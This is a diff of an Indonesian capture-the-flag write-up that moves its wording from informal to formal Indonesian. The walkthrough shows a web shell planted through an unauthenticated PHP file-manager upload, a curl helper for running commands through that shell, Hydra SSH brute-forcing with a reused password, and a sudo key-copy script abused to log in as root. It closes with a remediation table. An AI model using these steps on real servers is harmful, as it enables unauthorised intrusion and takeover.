@@ -9,9 +9,9 @@
 | Kerentanan | Upload tanpa login di file manager PHP custom (CWE-306, CWE-434), tanpa CVE |
 | Tanggal | 2026-11-30 |
 
-Di port 80 ada file manager PHP yang nerima upload tanpa login. Jadi kita tinggal taruh web shell, dan langsung masuk sebagai `www-data`. Di `/etc/passwd`, kolom GECOS milik `aaa` nyimpen petunjuk password: `root`. Ternyata password itu kepakai juga buat `aaa`, `bbb`, dan `ccc`. User `ccc` boleh menjalankan `/opt/ccc.sh` sebagai root tanpa password, dan skrip itu nyalin public key kita ke `authorized_keys` milik root. Dari situ tinggal SSH sebagai root.
+Di port 80 berjalan sebuah file manager PHP yang menerima upload tanpa login. Artinya, kita bisa langsung menaruh web shell di sana dan masuk sebagai `www-data`. Di `/etc/passwd`, kolom GECOS milik user `aaa` menyimpan petunjuk password: `root`. Ternyata password yang sama juga dipakai oleh `aaa`, `bbb`, dan `ccc`. User `ccc` diizinkan menjalankan `/opt/ccc.sh` sebagai root tanpa password, dan skrip itu menyalin public key kita ke `authorized_keys` milik root. Setelah itu, root tinggal satu perintah SSH lagi.
 
-Di sini juga gak ada CVE. File manager-nya custom, jadi celahnya ada di login yang gak ada, validasi upload yang gak ada, dan petunjuk password di `/etc/passwd`.
+Mesin ini juga tidak punya CVE. File manager-nya custom, jadi celahnya ada pada login yang tidak ada, validasi upload yang tidak ada, dan petunjuk password yang ditaruh di `/etc/passwd`.
 
 ```mermaid
 flowchart LR
@@ -42,7 +42,7 @@ PORT   STATE SERVICE VERSION
 Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
 ```
 
-Cuma port 22 dan 80 yang kebuka. SSH butuh kredensial yang belum kita punya, jadi jalan masuknya lewat web. Cookie `_sfm_xsrf` kasih tahu aplikasi apa yang dipakai:
+Hanya port 22 dan 80 yang terbuka. SSH membutuhkan kredensial yang belum kita punya, jadi jalan masuknya lewat web. Cookie `_sfm_xsrf` memberi tahu aplikasi apa yang dipakai:
 
 ```bash
 ┌──(nothspec㉿Nothspec)-[~]
@@ -53,13 +53,13 @@ Set-Cookie: _sfm_xsrf=823ac2272c505dafcc6a857c4a8f7a2f
 Content-Type: text/html; charset=UTF-8
 ```
 
-`-sI` bikin curl ngirim HEAD request, jadi yang balik cuma header. `_sfm_xsrf` itu token anti-CSRF punya Simple PHP File Manager (John Campbell, MIT). Halamannya kebuka tanpa login.
+`-sI` membuat curl mengirim HEAD request, jadi yang kembali hanya header. `_sfm_xsrf` adalah token anti-CSRF milik Simple PHP File Manager (John Campbell, MIT). Halamannya terbuka tanpa login.
 
 <img src="ui-web.png" alt="Halaman Simple PHP File Manager di 192.168.1.12" width="100%">
 
 ## 2. Web shell sebagai www-data
 
-File manager-nya nerima file PHP, dan Apache langsung menjalankannya. Form upload-nya ngirim `do=upload` dan naruh file di `file_data`, dan token XSRF-nya udah ada di halaman, jadi upload lewat browser cukup buat langkah ini. Simpan file ini sebagai `webshell.php`:
+File manager tersebut menerima file PHP, dan Apache langsung menjalankannya. Form upload mengirim `do=upload` dan menaruh file di `file_data`, sementara token XSRF sudah ada di halaman. Jadi upload lewat browser sudah cukup untuk langkah ini. Simpan file berikut sebagai `webshell.php`:
 
 ```php
 <?php
@@ -82,16 +82,16 @@ Upload lewat form (token XSRF dikirim otomatis oleh halaman), lalu jalankan peri
 </pre>
 ```
 
-Jadi satu perintah per request. Biar gak capek ngetik, saya pakai helper ini:
+Jadi hanya satu perintah per request. Supaya tidak capek mengetik, saya memakai helper ini:
 
 ```bash
 ┌──(nothspec㉿Nothspec)-[~]
 └─$ r() { curl -s -G "http://192.168.1.12/webshell.php" --data-urlencode "cmd=$1"; }
 ```
 
-Semua balasan dibungkus `<pre>`, jadi pembungkusnya gak saya tulis lagi mulai dari sini.
+Semua balasan dibungkus `<pre>`, jadi mulai dari sini pembungkusnya tidak saya tulis lagi.
 
-Kenapa upload-nya berhasil: handler di `index.php` (dibaca lewat shell) percaya aja sama folder dan nama file yang dikirim browser:
+Kenapa upload-nya berhasil? Handler di `index.php` (dibaca lewat shell) memercayai folder dan nama file yang dikirim browser:
 
 ```bash
 ┌──(nothspec㉿Nothspec)-[~]
@@ -122,11 +122,11 @@ bbb:x:1002:1002:,,,:/home/bbb:/bin/bash
 ccc:x:1003:1003:,,,:/home/ccc:/bin/bash
 ```
 
-GECOS itu kolom kelima yang isinya bebas. Di akun `aaa` isinya `pa**wd -> root`, yang kalau dibaca ya berarti passwordnya `root`. Ketiga user pakai `/bin/bash`, jadi semuanya bisa login lewat SSH.
+GECOS adalah kolom kelima yang isinya bebas. Di akun `aaa`, isinya `pa**wd -> root`, yang kalau dibaca berarti passwordnya `root`. Ketiga user memakai `/bin/bash`, jadi semuanya bisa login lewat SSH.
 
 <img src="passwd-hint.png" alt="Balasan web shell menampilkan /etc/passwd dengan petunjuk aaa" width="100%">
 
-Sebelum ninggalin shell, cek jalur lokal yang biasanya nyampe root: hak sudo, binary SUID, file yang bisa ditulis, dan apa pun yang dijalankan root pakai timer. Di sini tiga yang pertama buntu. `sudo` gak bisa minta password karena gak ada terminal, program SUID (yang berjalan sebagai root) cuma bawaan Debian, dan file yang bisa ditulis oleh `www-data` cuma dua, dua-duanya di folder web.
+Sebelum meninggalkan shell, cek jalur lokal yang biasanya mengarah ke root: hak sudo, binary SUID, file yang bisa ditulis, dan apa pun yang dijalankan root lewat timer. Di mesin ini tiga yang pertama buntu. `sudo` tidak bisa meminta password karena tidak ada terminal, program SUID (yang berjalan sebagai root) hanya bawaan Debian, dan file yang bisa ditulis `www-data` hanya dua, keduanya di folder web.
 
 ```bash
 ┌──(nothspec㉿Nothspec)-[~]
@@ -157,7 +157,7 @@ sudo: a password is required
 /var/www/html/index.php
 ```
 
-`grep -v` ngebuang `/proc`, `/sys`, dan `/dev`; mount itu memang bisa ditulis dan cuma nambah noise. Gak ada yang bisa ditulis di luar folder web, jadi pertanyaan berikutnya apa yang root biarin kebuka dengan sengaja. Ada dua hal yang menunjuk ke langkah berikutnya:
+`grep -v` membuang `/proc`, `/sys`, dan `/dev`; mount tersebut memang bisa ditulis dan hanya menambah noise. Tidak ada yang bisa ditulis di luar folder web, jadi pertanyaan berikutnya adalah apa yang sengaja dibiarkan terbuka oleh root. Ada dua hal yang menunjuk ke langkah berikutnya:
 
 ```bash
 ┌──(nothspec㉿Nothspec)-[~]
@@ -169,13 +169,13 @@ sudo: a password is required
 PermitRootLogin yes
 ```
 
-`/opt` punya skrip 69 byte milik root yang namanya mengacu ke user `ccc`, dan root boleh login lewat SSH. Jadi urutannya: cari password dulu (langkah 4), baru pakai akun `ccc`.
+`/opt` berisi skrip 69 byte milik root yang namanya mengacu ke user `ccc`, dan root diizinkan login lewat SSH. Jadi urutannya: cari password dulu (langkah 4), baru gunakan akun `ccc`.
 
 ---
 
 ## 4. Mencari password dari petunjuk
 
-Petunjuk `pa**wd -> root` gampangnya dibaca: passwordnya `root`. Karena ketiga user dibuat berbarengan, satu daftar password kita coba ke ketiganya sekaligus.
+Petunjuk `pa**wd -> root` gampangnya dibaca sebagai password `root`. Karena ketiga user dibuat berbarengan, satu daftar password bisa kita coba ke ketiganya sekaligus.
 
 ```bash
 ┌──(nothspec㉿Nothspec)-[~]
@@ -200,7 +200,7 @@ welcome
 ...
 ```
 
-Terus tembak kredensialnya ke SSH:
+Setelah itu, tembak kredensialnya ke SSH:
 
 ```bash
 ┌──(nothspec㉿Nothspec)-[~]
@@ -214,7 +214,7 @@ Hydra v9.6 (c) 2023 by van Hauser/THC & David Maciejak
 Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-11-30 17:20:34
 ```
 
-Ketiganya cocok dengan password `root`. Kita cek login langsung biar yakin:
+Ketiganya cocok dengan password `root`. Kita cek login langsung supaya yakin:
 
 ```bash
 ┌──(nothspec㉿Nothspec)-[~]
@@ -224,7 +224,7 @@ aaa@Baby:~$ id
 uid=1001(aaa) gid=1001(aaa) groups=1001(aaa)
 ```
 
-Jalankan `sudo -l` di tiap akun, hasilnya seperti tabel ini.
+Kalau `sudo -l` dijalankan di tiap akun, hasilnya seperti tabel berikut.
 
 | User | Password | Hak sudo |
 | --- | --- | --- |
@@ -232,7 +232,7 @@ Jalankan `sudo -l` di tiap akun, hasilnya seperti tabel ini.
 | `bbb` | `root` | `(ALL) NOPASSWD: /usr/bin/ls` |
 | `ccc` | `root` | `(ALL) NOPASSWD: /opt/ccc.sh` |
 
-`NOPASSWD` artinya sudo gak akan nanya password. `wc` dan `ls` gak ngasih shell. Yang penting itu `ccc`:
+`NOPASSWD` berarti sudo tidak akan menanyakan password. `wc` dan `ls` tidak memberi shell. Yang penting adalah `ccc`:
 
 ```bash
 ┌──(nothspec㉿Nothspec)-[~]
@@ -251,23 +251,23 @@ User ccc may run the following commands on Baby:
 
 ## 5. Dari ccc ke root
 
-Skrip `/opt/ccc.sh` gak bisa dibaca oleh `ccc`, jadi jalankan dulu aja. Pesan errornya malah kasih tahu skrip itu butuh apa:
+Skrip `/opt/ccc.sh` tidak bisa dibaca oleh `ccc`, jadi jalankan saja dulu. Pesan errornya justru memberi tahu apa yang dibutuhkan skrip:
 
 ```bash
 ccc@Baby:~$ sudo /opt/ccc.sh
 cp: cannot stat '/home/ccc/.ssh/id_rsa.pub': No such file or directory
 ```
 
-Intinya skrip mau nyalin public key `ccc` ke tempat milik root. Karena file-nya belum ada, penyalinan gagal.
+Intinya, skrip itu ingin menyalin public key milik `ccc` ke tempat milik root. Karena file-nya belum ada, penyalinan gagal.
 
-Bikin pasangan kunci dulu. Private key tetap dipegang `ccc`, yang disalin nanti public key-nya:
+Buat pasangan kunci dulu. Private key tetap dipegang `ccc`, sedangkan yang disalin nanti adalah public key-nya:
 
 ```bash
 ccc@Baby:~$ mkdir -p ~/.ssh
 ccc@Baby:~$ ssh-keygen -t rsa -b 2048 -N "" -f ~/.ssh/id_rsa
 ```
 
-`-N ""` bikin passphrase kosong biar key bisa dipakai tanpa prompt, dan `-f` nulis ke path yang dibaca skrip.
+`-N ""` membuat passphrase kosong supaya key bisa dipakai tanpa prompt, dan `-f` menulis key ke path yang dibaca skrip.
 
 Jalankan skripnya lagi:
 
@@ -277,7 +277,7 @@ ccc@Baby:~$ echo $?
 0
 ```
 
-`authorized_keys` itu daftar kunci yang boleh login sebagai user tersebut. Karena skrip tadi jalan sebagai root, kunci kita sekarang ada di daftar kunci root. Login pakai private key yang cocok:
+`authorized_keys` adalah daftar kunci yang boleh login sebagai user tersebut. Karena skrip tadi berjalan sebagai root, kunci kita sekarang ada di daftar kunci root. Login memakai private key yang cocok:
 
 ```bash
 ccc@Baby:~$ ssh -i ~/.ssh/id_rsa root@127.0.0.1
@@ -285,7 +285,7 @@ root@Baby:~# id
 uid=0(root) gid=0(root) groups=0(root)
 ```
 
-Sekarang kita sudah root, jadi isi skripnya bisa dibaca. Ternyata isinya persis seperti yang disiratkan error tadi:
+Sekarang kita sudah root, jadi isi skripnya bisa dibaca. Ternyata isinya persis seperti yang disiratkan pesan error tadi:
 
 ```bash
 root@Baby:~# cat /opt/ccc.sh
@@ -294,7 +294,7 @@ root@Baby:~# cat /opt/ccc.sh
 cp /home/ccc/.ssh/id_rsa.pub /root/.ssh/authorized_keys
 ```
 
-Perintah `ssh` tadi tetap dijalankan oleh `ccc`. Yang berubah adalah sesi barunya: sshd mencocokkan private key kita dengan public key di `/root/.ssh/authorized_keys`, lalu membuka shell sebagai root. Ini beda dengan `sudo /opt/ccc.sh`, yang cuma menjalankan satu skrip sebagai root dan prompt tetap `ccc`.
+Perintah `ssh` tadi tetap dijalankan oleh `ccc`. Yang berubah adalah sesi barunya: sshd mencocokkan private key kita dengan public key di `/root/.ssh/authorized_keys`, lalu membuka shell sebagai root. Ini berbeda dari `sudo /opt/ccc.sh`, yang hanya menjalankan satu skrip sebagai root dan membiarkan prompt tetap di `ccc`.
 
 Login root dari jaringan juga berhasil, karena `PermitRootLogin yes` aktif.
 
@@ -312,7 +312,7 @@ root@Baby:~# cat /root/root.txt
 
 | Flag | Path | Catatan |
 | --- | --- | --- |
-| User | `/home/bbb/user.txt` | `-rwx------ root root`. File-nya ada di home `bbb`, tapi pemiliknya root, jadi `bbb` sendiri gak bisa baca. Flag ini baru bisa diambil setelah kita jadi root |
+| User | `/home/bbb/user.txt` | `-rwx------ root root`. File-nya ada di home `bbb`, tetapi pemiliknya root, jadi `bbb` sendiri tidak bisa membacanya. Flag ini baru bisa diambil setelah kita menjadi root |
 | Root | `/root/root.txt` | `-rw-r--r-- root root` |
 
 ---
@@ -321,11 +321,11 @@ root@Baby:~# cat /root/root.txt
 
 | # | Temuan | Dampak | Perbaikan |
 | --- | --- | --- | --- |
-| 1 | Simple PHP File Manager dipasang tanpa login, folder web bisa ditulis, dan upload gak divalidasi | Siapa pun bisa jalanin perintah sebagai `www-data` | Hapus file manager-nya dari server, atau aktifkan blok password, cek ekstensi dan tipe file, simpan upload di luar folder web, cabut izin eksekusi |
-| 2 | `var_dump()` masih ketinggalan di handler upload | Bocorin data POST dan path file sementara | Hapus output debug-nya |
-| 3 | Password lemah dan dipakai bareng (`root`) buat `aaa`, `bbb`, `ccc`, plus petunjuknya ditaruh di kolom GECOS | Ketiga akun gampang ditebak | Pakai password unik dan kuat, jangan taruh petunjuk password di `/etc/passwd` |
-| 4 | `sudo NOPASSWD` di skrip yang nyalin file milik penyerang ke daftar kunci root | `ccc` langsung bisa jadi root | Jangan biarin skrip privileged percaya sama file milik user; pakai kunci khusus milik root atau matikan fitur salin kunci |
-| 5 | `PermitRootLogin yes` | Login root pakai kunci bisa dilakukan dari jaringan mana pun | `PermitRootLogin prohibit-password` (atau `no`) dan batasi `AllowUsers` |
-| 6 | User lokal dan aturan sudo tambahan yang gak kepakai (`aaa`, `bbb` dengan `wc` dan `ls`) | Nambah bagian yang bisa diserang | Hapus akun dan aturan sudo yang gak dipakai |
+| 1 | Simple PHP File Manager dipasang tanpa login, folder web bisa ditulis, dan upload tidak divalidasi | Siapa pun bisa menjalankan perintah sebagai `www-data` | Hapus file manager-nya dari server, atau aktifkan blok password, cek ekstensi dan tipe file, simpan upload di luar folder web, cabut izin eksekusi |
+| 2 | `var_dump()` masih tertinggal di handler upload | Membocorkan data POST dan path file sementara | Hapus output debug-nya |
+| 3 | Password lemah dan dipakai bersama (`root`) untuk `aaa`, `bbb`, `ccc`, plus petunjuknya ditaruh di kolom GECOS | Ketiga akun mudah ditebak | Pakai password unik dan kuat, jangan taruh petunjuk password di `/etc/passwd` |
+| 4 | `sudo NOPASSWD` pada skrip yang menyalin file milik penyerang ke daftar kunci root | `ccc` bisa langsung menjadi root | Jangan biarkan skrip privileged memercayai file milik user; pakai kunci khusus milik root atau matikan fitur salin kunci |
+| 5 | `PermitRootLogin yes` | Login root memakai kunci bisa dilakukan dari jaringan mana pun | `PermitRootLogin prohibit-password` (atau `no`) dan batasi `AllowUsers` |
+| 6 | User lokal dan aturan sudo tambahan yang tidak terpakai (`aaa`, `bbb` dengan `wc` dan `ls`) | Menambah bagian yang bisa diserang | Hapus akun dan aturan sudo yang tidak dipakai |
 
-Empat kesalahan kecil yang bikin root bisa diambil: upload tanpa login, petunjuk password di `/etc/passwd`, password yang dipakai berulang, dan skrip sudo yang memasang kunci penyerang untuk root.
+Jadi ada empat kesalahan kecil yang membuat root bisa diambil: upload tanpa login, petunjuk password di `/etc/passwd`, password yang dipakai berulang, dan skrip sudo yang memasang kunci penyerang untuk root.
